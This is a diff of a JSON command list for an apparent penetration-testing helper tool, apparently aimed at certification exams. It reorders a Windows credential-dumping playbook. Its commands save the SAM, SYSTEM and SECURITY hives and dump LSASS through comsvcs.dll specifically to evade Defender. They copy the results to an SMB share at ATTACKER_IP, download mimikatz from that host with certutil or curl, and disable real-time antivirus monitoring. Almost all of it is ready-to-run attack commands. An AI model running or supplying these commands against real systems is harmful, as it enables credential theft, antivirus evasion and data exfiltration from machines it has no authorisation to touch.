@@ -21825,10 +21825,84 @@
     "env": "kali"
    },
    {
-    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/mimikatz.exe %TEMP%\\mk.exe\"",
-    "explanation": "Pull mimikatz from ~/evil on Kali (python3 -m http.server 8081 there)",
+    "cmd": "cmd /c \"reg save HKLM\\SAM %TEMP%\\sam & reg save HKLM\\SYSTEM %TEMP%\\sys & reg save HKLM\\SECURITY %TEMP%\\sec\"",
+    "explanation": "The AV-safe dump — do this FIRST. It always works from a SYSTEM/admin shell and leaves nothing for AV to catch. Saves SAM (local hashes), SYSTEM (boot key) and SECURITY (LSA secrets + cached domain logons).",
     "section": "DUMP",
     "route": "A shell on the box"
+   },
+   {
+    "cmd": "impacket-smbserver s . -smb2support -username k -password k",
+    "explanation": "In an empty folder: an SMB share to copy the hives back to. Username and password because current Windows refuses guest shares",
+    "section": "DUMP",
+    "route": "A shell on the box",
+    "shell": "cmd",
+    "env": "kali"
+   },
+   {
+    "cmd": "cmd /c \"net use \\\\ATTACKER_IP\\s /user:k k && copy %TEMP%\\sam \\\\ATTACKER_IP\\s\\sam && copy %TEMP%\\sys \\\\ATTACKER_IP\\s\\sys && copy %TEMP%\\sec \\\\ATTACKER_IP\\s\\sec\"",
+    "explanation": "On the box: mount the Kali share and copy the three hives back. && so each step fails fast - error 67 means the smbserver above isn't running yet.",
+    "section": "DUMP",
+    "route": "A shell on the box",
+    "shell": "cmd"
+   },
+   {
+    "cmd": "download C:/Users/<USER>/AppData/Local/Temp/sam",
+    "explanation": "evil-winrm built-in: pulls the file to the folder you started evil-winrm from. Run it again for %TEMP%\\sys and %TEMP%\\sec. Path = what cmd /c \"echo %TEMP%\" printed, forward slashes.",
+    "section": "DUMP",
+    "route": "A shell on the box",
+    "shell": "ps",
+    "fallback": true,
+    "useWhen": "you have a WinRM shell rather than the share"
+   },
+   {
+    "cmd": "impacket-secretsdump -sam sam -system sys -security sec LOCAL -outputfile dump",
+    "explanation": "Kali: parse the hives -> local SAM hashes, cached domain logons (DCC2, crack with hashcat -m 2100) and _SC_ service passwords in cleartext · -outputfile dump writes dump.sam / dump.secrets for the Loot importer.",
+    "section": "DUMP",
+    "route": "A shell on the box",
+    "env": "kali"
+   },
+   {
+    "cmd": "cmd /c \"tasklist | findstr lsass\"",
+    "explanation": "LSASS the AV-safe way - the hives do not give you logged-on creds. First get the lsass.exe PID (the number in the second column).",
+    "section": "DUMP",
+    "route": "A shell on the box",
+    "shell": "cmd"
+   },
+   {
+    "cmd": "cmd /c \"rundll32 C:\\Windows\\System32\\comsvcs.dll, MiniDump <LSASS_PID> %TEMP%\\lsass.dmp full\"",
+    "explanation": "Dump LSASS with the comsvcs.dll LOLBin - Defender lets this through where it blocks mimikatz. Replace <LSASS_PID> with the PID above. 'MiniDump' is case-sensitive and the comma is required.",
+    "section": "DUMP",
+    "route": "A shell on the box",
+    "shell": "cmd"
+   },
+   {
+    "cmd": "cmd /c \"net use \\\\ATTACKER_IP\\s /user:k k && copy %TEMP%\\lsass.dmp \\\\ATTACKER_IP\\s\\lsass.dmp\"",
+    "explanation": "Copy the dump back over the same Kali share (or 'download ...\\lsass.dmp' in evil-winrm).",
+    "section": "DUMP",
+    "route": "A shell on the box",
+    "shell": "cmd"
+   },
+   {
+    "cmd": "pypykatz lsa minidump lsass.dmp",
+    "explanation": "Kali: parse the dump -> logged-on users' cleartext passwords and NT hashes, which the hives cannot give you. This is where a Domain Admin session on this box becomes your DC credential.",
+    "section": "DUMP",
+    "route": "A shell on the box",
+    "env": "kali"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "Upload mk.txt to Loot → Loot tab · Import a dump (paste it or drop the file). It parses the logonpasswords / SAM / secrets inside into spray lists",
+    "section": "DUMP",
+    "route": "A shell on the box"
+   },
+   {
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/mimikatz.exe %TEMP%\\mk.exe\"",
+    "explanation": "Fallback - mimikatz. On a default box it is blocked ('Access is denied'); the hives + minidump above are the exam-safe path. Pull it from ~/evil (python3 -m http.server 8081 there).",
+    "section": "DUMP",
+    "route": "A shell on the box",
+    "fallback": true,
+    "useWhen": "the box has no AV, or you turned Defender off (Set-MpPreference -DisableRealtimeMonitoring $true as SYSTEM) - otherwise mimikatz is blocked"
    },
    {
     "cmd": "cmd /c \"curl http://ATTACKER_IP:8081/mimikatz.exe -o %TEMP%\\mk.exe\"",
@@ -21855,90 +21929,102 @@
    },
    {
     "cmd": "cmd /c \"if exist %TEMP%\\mk.exe (echo OK) else (echo MISSING)\"",
-    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on %TEMP% can say File Not Found for a file that is there.",
+    "explanation": "MISSING = the download failed or Defender ate it -> go back to the hives / minidump method above.",
     "section": "DUMP",
-    "route": "A shell on the box"
+    "route": "A shell on the box",
+    "fallback": true
    },
    {
     "cmd": "cmd /c \"%TEMP%\\mk.exe privilege::debug sekurlsa::logonpasswords lsadump::sam lsadump::secrets lsadump::cache exit > %TEMP%\\mk.txt\"",
-    "explanation": "LSASS logons (cleartext, NT hashes of everyone logged on), the local SAM and LSA secrets (service-account passwords) in one run. Needs an elevated or SYSTEM shell · \"log\" writes everything to mk.txt so you can take the file instead of a screenshot · lsadump::cache: cached domain logons (DCC2) of users who signed in here - crack with hashcat -m 2100, they cannot be passed. Paste the mk.txt into Loot: the MsCacheV2 lines go in as DCC2 creds Output goes to mk.txt (a \"log <path>\" argument would need quotes, which break in evil-winrm).",
+    "explanation": "mimikatz in one run: LSASS logons + local SAM + LSA secrets + cached domain logons (DCC2). Needs SYSTEM/elevated · output to mk.txt so you take the file, not a screenshot.",
     "section": "DUMP",
-    "route": "A shell on the box"
+    "route": "A shell on the box",
+    "fallback": true
    },
    {
     "section": "DUMP",
     "route": "A shell on the box",
     "shell": "ps",
     "cmd": "cmd /c \"echo %TEMP%\"",
-    "explanation": "Your real Temp path - the evil-winrm upload / download below needs it with forward slashes"
+    "explanation": "Your real Temp path - the evil-winrm upload / download below needs it with forward slashes",
+    "fallback": true
    },
    {
     "cmd": "download C:/Users/<USER>/AppData/Local/Temp/mk.txt",
     "explanation": "evil-winrm built-in: pulls mk.txt to the folder you launched evil-winrm from. Path = what cmd /c \"echo %TEMP%\" printed, forward slashes.",
     "section": "DUMP",
     "route": "A shell on the box",
-    "shell": "ps"
-   },
-   {
-    "cmd": "impacket-smbserver s . -smb2support -username k -password k",
-    "explanation": "In an empty folder: an SMB share to copy the hives back to. Username and password because current Windows refuses guest shares",
-    "section": "DUMP",
-    "route": "A shell on the box",
-    "shell": "cmd",
-    "env": "kali"
+    "shell": "ps",
+    "fallback": true
    },
    {
     "cmd": "cmd /c \"net use \\\\ATTACKER_IP\\s /user:k k && copy %TEMP%\\mk.txt \\\\ATTACKER_IP\\s\\mk.txt\"",
     "explanation": "On the box: mount the Kali share and copy mk.txt. && so copy only runs when net use succeeded - error 67 'network name cannot be found' means the smbserver above isn't running yet",
     "section": "DUMP",
     "route": "A shell on the box",
+    "shell": "cmd",
+    "fallback": true
+   },
+   {
+    "cmd": "cmd /c \"reg save HKLM\\SAM %TEMP%\\sam & reg save HKLM\\SYSTEM %TEMP%\\sys & reg save HKLM\\SECURITY %TEMP%\\sec\"",
+    "explanation": "The AV-safe dump - do this FIRST. Saves the three hives; nothing for AV to catch. Wrapped in cmd /c so the & chain runs from any prompt.",
+    "section": "DUMP",
+    "route": "RDP session on the box"
+   },
+   {
+    "cmd": "cmd /c \"robocopy %TEMP% \\\\tsclient\\evil sam sys sec\"",
+    "explanation": "Copy the hives back to ~/evil over the same shared drive",
+    "section": "DUMP",
+    "route": "RDP session on the box"
+   },
+   {
+    "cmd": "impacket-secretsdump -sam sam -system sys -security sec LOCAL -outputfile dump",
+    "explanation": "Kali, in ~/evil: parse the hives -> local SAM hashes, cached domain logons (DCC2) and _SC_ service passwords · -outputfile dump for the Loot importer.",
+    "section": "DUMP",
+    "route": "RDP session on the box",
+    "env": "kali"
+   },
+   {
+    "cmd": "cmd /c \"tasklist | findstr lsass\"",
+    "explanation": "LSASS the AV-safe way - get the lsass.exe PID (second column).",
+    "section": "DUMP",
+    "route": "RDP session on the box",
     "shell": "cmd"
+   },
+   {
+    "cmd": "cmd /c \"rundll32 C:\\Windows\\System32\\comsvcs.dll, MiniDump <LSASS_PID> %TEMP%\\lsass.dmp full\"",
+    "explanation": "comsvcs.dll LOLBin dump of LSASS - dodges the AV that kills mimikatz. Replace <LSASS_PID>; 'MiniDump' is case-sensitive, comma required.",
+    "section": "DUMP",
+    "route": "RDP session on the box",
+    "shell": "cmd"
+   },
+   {
+    "cmd": "cmd /c \"robocopy %TEMP% \\\\tsclient\\evil lsass.dmp\"",
+    "explanation": "Copy the dump back to ~/evil over the RDP shared drive.",
+    "section": "DUMP",
+    "route": "RDP session on the box"
+   },
+   {
+    "cmd": "pypykatz lsa minidump lsass.dmp",
+    "explanation": "Kali: logged-on cleartext + NT hashes the hives miss - where a DA session on this box becomes your DC credential.",
+    "section": "DUMP",
+    "route": "RDP session on the box",
+    "env": "kali"
    },
    {
     "cmd": "",
     "step": true,
     "explanation": "Upload mk.txt to Loot → Loot tab · Import a dump (paste it or drop the file). It parses the logonpasswords / SAM / secrets inside into spray lists",
     "section": "DUMP",
-    "route": "A shell on the box"
-   },
-   {
-    "cmd": "cmd /c \"reg save HKLM\\SAM %TEMP%\\sam & reg save HKLM\\SYSTEM %TEMP%\\sys & reg save HKLM\\SECURITY %TEMP%\\sec\"",
-    "explanation": "Save the three hives - nothing for AV to catch",
-    "section": "DUMP",
-    "route": "A shell on the box",
-    "fallback": true,
-    "useWhen": "mimikatz is deleted by AV or will not run"
-   },
-   {
-    "cmd": "cmd /c \"net use \\\\ATTACKER_IP\\s /user:k k && copy %TEMP%\\sam \\\\ATTACKER_IP\\s\\sam && copy %TEMP%\\sys \\\\ATTACKER_IP\\s\\sys && copy %TEMP%\\sec \\\\ATTACKER_IP\\s\\sec\"",
-    "explanation": "On the box: mount the Kali share and copy the hives. && so each step fails fast - stops at the first copy that can't reach the share",
-    "section": "DUMP",
-    "route": "A shell on the box",
-    "shell": "cmd",
-    "fallback": true,
-    "useWhen": "mimikatz didn't write mk.txt (Defender ate it or LSASS is protected) - the reg-save path fell back to just now"
-   },
-   {
-    "cmd": "download C:/Users/<USER>/AppData/Local/Temp/sam",
-    "explanation": "evil-winrm built-in: pulls the file to the folder you started evil-winrm from. Run it again for %TEMP%\\sys and %TEMP%\\sec. Path = what cmd /c \"echo %TEMP%\" printed, forward slashes.",
-    "section": "DUMP",
-    "route": "A shell on the box",
-    "shell": "ps",
-    "fallback": true
-   },
-   {
-    "cmd": "impacket-secretsdump -sam sam -system sys -security sec LOCAL -outputfile dump",
-    "explanation": "Parse the hives. SAM gives the local hashes, SECURITY the cached domain logons (DCC2) and _SC_ service passwords · -outputfile dump writes dump.sam / dump.secrets / dump.ntds for the Loot importer",
-    "section": "DUMP",
-    "route": "A shell on the box",
-    "fallback": true,
-    "env": "kali"
+    "route": "RDP session on the box"
    },
    {
     "cmd": "cmd /c \"copy \\\\tsclient\\evil\\mimikatz.exe %TEMP%\\mk.exe\"",
-    "explanation": "On the box: mimikatz from the shared drive",
+    "explanation": "Fallback - mimikatz from the RDP shared drive. On a default box it is blocked ('Access is denied'); the hives + minidump above are the exam-safe path.",
     "section": "DUMP",
-    "route": "RDP session on the box"
+    "route": "RDP session on the box",
+    "fallback": true,
+    "useWhen": "the box has no AV, or Defender is disabled - otherwise mimikatz is blocked"
    },
    {
     "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/mimikatz.exe %TEMP%\\mk.exe\"",
@@ -21969,49 +22055,22 @@
     "cmd": "cmd /c \"if exist %TEMP%\\mk.exe (echo OK) else (echo MISSING)\"",
     "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on %TEMP% can say File Not Found for a file that is there.",
     "section": "DUMP",
-    "route": "RDP session on the box"
+    "route": "RDP session on the box",
+    "fallback": true
    },
    {
     "cmd": "cmd /c \"%TEMP%\\mk.exe privilege::debug sekurlsa::logonpasswords lsadump::sam lsadump::secrets lsadump::cache exit > %TEMP%\\mk.txt\"",
     "explanation": "LSASS logons, the local SAM and LSA secrets in one run. Needs an elevated cmd - right-click → Run as administrator in the RDP session · \"log\" writes everything to mk.txt so you can take the file instead of a screenshot · lsadump::cache: cached domain logons (DCC2) of users who signed in here - crack with hashcat -m 2100, they cannot be passed. Paste the mk.txt into Loot: the MsCacheV2 lines go in as DCC2 creds Output goes to mk.txt (a \"log <path>\" argument would need quotes, which break in evil-winrm).",
     "section": "DUMP",
-    "route": "RDP session on the box"
+    "route": "RDP session on the box",
+    "fallback": true
    },
    {
     "cmd": "cmd /c \"copy %TEMP%\\mk.txt \\\\tsclient\\evil\\mk.txt\"",
     "explanation": "RDP: mk.txt lands in ~/evil on Kali through the shared drive",
     "section": "DUMP",
-    "route": "RDP session on the box"
-   },
-   {
-    "cmd": "",
-    "step": true,
-    "explanation": "Upload mk.txt to Loot → Loot tab · Import a dump (paste it or drop the file). It parses the logonpasswords / SAM / secrets inside into spray lists",
-    "section": "DUMP",
-    "route": "RDP session on the box"
-   },
-   {
-    "cmd": "cmd /c \"reg save HKLM\\SAM %TEMP%\\sam & reg save HKLM\\SYSTEM %TEMP%\\sys & reg save HKLM\\SECURITY %TEMP%\\sec\"",
-    "explanation": "Save the three hives - nothing for AV to catch. Wrapped in cmd /c so the & chain also runs from a PowerShell / evil-winrm prompt",
-    "section": "DUMP",
-    "route": "RDP session on the box",
-    "fallback": true,
-    "useWhen": "mimikatz is deleted by AV or will not run"
-   },
-   {
-    "cmd": "cmd /c \"robocopy %TEMP% \\\\tsclient\\evil sam sys sec\"",
-    "explanation": "Copy the hives back to ~/evil over the same shared drive",
-    "section": "DUMP",
     "route": "RDP session on the box",
     "fallback": true
-   },
-   {
-    "cmd": "impacket-secretsdump -sam sam -system sys -security sec LOCAL -outputfile dump",
-    "explanation": "Kali, in ~/evil: parse the hives · -outputfile dump writes dump.sam / dump.secrets / dump.ntds for the Loot importer",
-    "section": "DUMP",
-    "route": "RDP session on the box",
-    "fallback": true,
-    "env": "kali"
    },
    {
     "cmd": "",
